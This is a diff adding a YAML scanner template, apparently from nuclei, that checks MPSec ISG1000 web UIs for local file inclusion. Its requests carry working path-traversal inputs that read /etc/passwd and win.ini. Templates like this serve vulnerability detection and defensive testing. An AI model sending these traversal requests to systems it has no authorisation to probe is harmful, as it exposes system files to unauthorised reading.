@@ -1,0 +1,37 @@
+id: mpsec-lfi
+name: MPSec ISG1000 - Local File Inclusion
+author: pikpikcu
+severity: high
+description: MPSec ISG1000 is vulnerable to local file inclusion.
+tags:
+- mpsec
+- lfi
+- vuln
+- nuclei
+references:
+- https://twitter.com/sec715/status/1402884871173795842
+info:
+  cwe-id: CWE-22
+  cvss-score: 7.5
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /webui/?g=sys_dia_data_down&file_name=../../../../../../../../../../../../etc/passwd
+  - /webui/?g=sys_dia_data_down&file_name=../../../../../../../../../../../../c:/windows/win.ini
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - (?-ms:for 16-bit app support)
+    - (?-ms:root:.*:0:0:)
+  - type: status
+    status:
+    - 200
+  - type: word
+    part: header
+    words:
+    - text/plain
+    case-insensitive: true
